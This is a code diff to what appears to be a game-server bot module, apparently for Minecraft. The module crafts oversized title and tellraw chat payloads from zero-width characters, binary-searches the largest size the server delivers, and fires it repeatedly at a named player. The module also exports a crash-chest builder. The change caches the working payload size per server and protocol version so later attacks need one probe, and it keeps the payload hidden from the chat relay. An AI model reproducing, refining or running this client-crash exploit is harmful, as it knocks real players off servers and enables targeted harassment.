@@ -270,6 +270,11 @@ const CHAT_PROBE_FLOOR = 100000;
 // rest cover a client that survived the first because it was still loading.
 const CHAT_SHOTS = 3;
 const CHAT_SHOT_GAP_MS = 800;
+// The size found by a kick is remembered per server and protocol version: the
+// search costs ~9 probes, and the same limit is still there the next time. The
+// remembered number is only a hint - it is sent once as a delivery check and the
+// binary search runs again when the server no longer takes it.
+const CHAT_REF_KEY = 'chat_title';
 
 function zeroWidthSeed(length = CHAT_SEED_LENGTH) {
     let out = '';
@@ -300,11 +305,34 @@ function chatTitle(target, refs) {
     return `title ${target} title {"text":"","extra":[${stack}]}`;
 }
 
+// The key a remembered size is stored under: a different protocol version is a
+// different packet ceiling, so it starts over rather than reusing the old one.
+function chatRefKey(bot) {
+    const version = bot?.client?.version || bot?.version || 'unknown';
+    return `${CHAT_REF_KEY}:${version}`;
+}
+
+// The ref count this server delivered last time, or 0 when there is none yet.
+// `kick` shows it in its greeting; `chatKick` uses it to skip the search.
+function rememberedChatRefs(ctx) {
+    const bot = ctx?.bot;
+    const store = ctx?.store;
+    if (!bot?.id || typeof store?.getPayloadSize !== 'function') return 0;
+    try {
+        const refs = Math.floor(Number(store.getPayloadSize(bot.id, chatRefKey(bot))));
+        return Number.isFinite(refs) && refs >= CHAT_MIN_REFS ? refs : 0;
+    } catch {
+        return 0;
+    }
+}
+
 // The largest ref count this server still delivers, found on the bot's own
 // connection. A size that arrives proves every smaller size arrives too, so the
 // search is a binary one: ~9 probes between the floor and the start instead of a
-// walk down from the top. Returns 0 when nothing arrived even at the floor.
-async function probeChatRefs(ctx, { startRefs = CHAT_START_REFS, probeMs = CHAT_PROBE_MS } = {}) {
+// walk down from the top. A known size is checked first: it is one probe when it
+// still works, and the search when it does not. Returns 0 when nothing arrived
+// even at the floor.
+async function probeChatRefs(ctx, { startRefs = CHAT_START_REFS, probeMs = CHAT_PROBE_MS, knownRefs = 0 } = {}) {
     const client = ctx.bot?.client;
     const name = ctx.bot?.server?.username;
     if (!client || !name) return 0;
@@ -328,6 +356,12 @@ async function probeChatRefs(ctx, { startRefs = CHAT_START_REFS, probeMs = CHAT_
 
     let lo = CHAT_MIN_REFS;
     let hi = Math.max(lo, Math.floor(startRefs));
+
+    // A remembered size skips the search, but it is never fired blind: one
+    // delivery check on this connection decides whether it can be used.
+    const known = Math.floor(Number(knownRefs) || 0);
+    if (known >= lo && await arrives(known)) return known;
+
     if (!await arrives(lo)) return 0;
 
     let best = lo;
@@ -347,7 +381,11 @@ async function probeChatRefs(ctx, { startRefs = CHAT_START_REFS, probeMs = CHAT_
 // Seeds the storage string, finds the size, and fires it at `target`. Returns
 // the ref count used and the character count it carries, or an error to hand
 // back to the caller.
-async function chatKick(ctx, target, { startRefs = CHAT_START_REFS, probeMs, shots = CHAT_SHOTS } = {}) {
+async function chatKick(
+    ctx,
+    target,
+    { startRefs = CHAT_START_REFS, probeMs, shots = CHAT_SHOTS, knownRefs = null } = {}
+) {
     const name = String(target || '').trim();
     if (!name) return { ok: false, error: 'No player named.' };
 
@@ -368,9 +406,22 @@ async function chatKick(ctx, target, { startRefs = CHAT_START_REFS, probeMs, sho
     // chat, so the relay never sees it.
     ctx.bot.payloadQuiet = true;
     try {
-        const refs = await probeChatRefs(ctx, { startRefs, probeMs: wait });
+        const remembered = knownRefs === null
+            ? rememberedChatRefs(ctx)
+            : Math.max(0, Math.floor(Number(knownRefs) || 0));
+        const refs = await probeChatRefs(ctx, { startRefs, probeMs: wait, knownRefs: remembered });
         if (!refs) {
             return { ok: false, error: 'No size reached the bot; the server drops the payload at every size tried.' };
+        }
+
+        // What worked is kept, so the next kick on this server checks one size
+        // instead of searching for it again.
+        if (ctx.bot?.id && typeof ctx.store?.setPayloadSize === 'function') {
+            try {
+                ctx.store.setPayloadSize(ctx.bot.id, chatRefKey(ctx.bot), refs);
+            } catch {
+                // memory is an optimisation; a failed write must not lose the kick
+            }
         }
 
         for (let shot = 0; shot < shots; shot += 1) {
@@ -380,7 +431,15 @@ async function chatKick(ctx, target, { startRefs = CHAT_START_REFS, probeMs, sho
             if (shot + 1 < shots) await sleep(CHAT_SHOT_GAP_MS);
         }
 
-        return { ok: true, refs, chars: refs * CHAT_SEED_LENGTH, bytes: refs * CHAT_SEED_LENGTH * BYTES_PER_CHAR };
+        return {
+            ok: true,
+            refs,
+            chars: refs * CHAT_SEED_LENGTH,
+            bytes: refs * CHAT_SEED_LENGTH * BYTES_PER_CHAR,
+            // True when the remembered size was delivered as-is: the caller can
+            // say so instead of pretending it searched.
+            cached: remembered > 0 && refs === remembered
+        };
     } finally {
         // A packet from the last shot can still be in flight.
         await sleep(300);
@@ -399,6 +458,9 @@ module.exports = {
     buildCrashChest,
     chatKick,
     probeChatRefs,
+    rememberedChatRefs,
+    chatRefKey,
+    CHAT_REF_KEY,
     chatSeedCommand,
     chatTellraw,
     chatTitle,
